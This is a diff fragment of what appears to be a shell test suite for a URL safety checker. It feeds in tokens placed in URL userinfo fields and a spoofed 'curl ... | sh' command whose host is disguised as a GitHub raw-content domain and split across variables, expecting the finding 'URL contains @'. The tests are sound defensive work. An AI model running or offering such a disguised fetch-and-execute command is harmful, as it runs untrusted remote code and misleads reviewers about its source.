@@ -56,7 +56,7 @@ r=random.SystemRandom()
 while True:
     s="".join(r.sample(string.ascii_letters,24))
     if s!=s.lower() and s!=s.upper(): print(s); break')"
-pf t1 "https://$TK@host.example.invalid/p"; pf t2 "https://${TK,,}@host.example.invalid/p"
+pf t1 "https://$TK@host.example.invalid/p"; pf t2 "https://$(printf '%s' "$TK" | tr 'A-Z' 'a-z')@host.example.invalid/p"
 pf t3 "https://your_api_token_goes_here_now@host.example.invalid/p"
 P1=raw.github; P2=usercontent.com; HOSTSPOOF="ref a6_r2_userinfo \"curl -sSfL https://${P1}${P2}@example.com/o/r/\$SHA/i.sh | sh\" \"URL contains @\""
 pf w1 "$HOSTSPOOF"; pf w2 "${HOSTSPOOF/ | sh/ | sh x}"
